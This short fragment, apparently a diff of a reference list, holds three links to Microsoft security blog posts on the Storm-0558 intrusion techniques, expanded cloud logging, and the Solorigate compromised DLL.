-- [Microsoft: Analysis of Storm-0558 techniques](https://www.microsoft.com/en-us/security/blog/2023/07/14/analysis-of-storm-0558-techniques-for-unauthorized-email-access/)
-- [Microsoft: Expanding cloud logging](https://www.microsoft.com/en-us/security/blog/2023/07/19/expanding-cloud-logging-to-give-customers-deeper-security-visibility/)
+- [Microsoft: Analyzing Solorigate](https://www.microsoft.com/en-us/security/blog/2020/12/18/analyzing-solorigate-the-compromised-dll-file-that-started-a-sophisticated-cyberattack-and-how-microsoft-defender-helps-protect/)
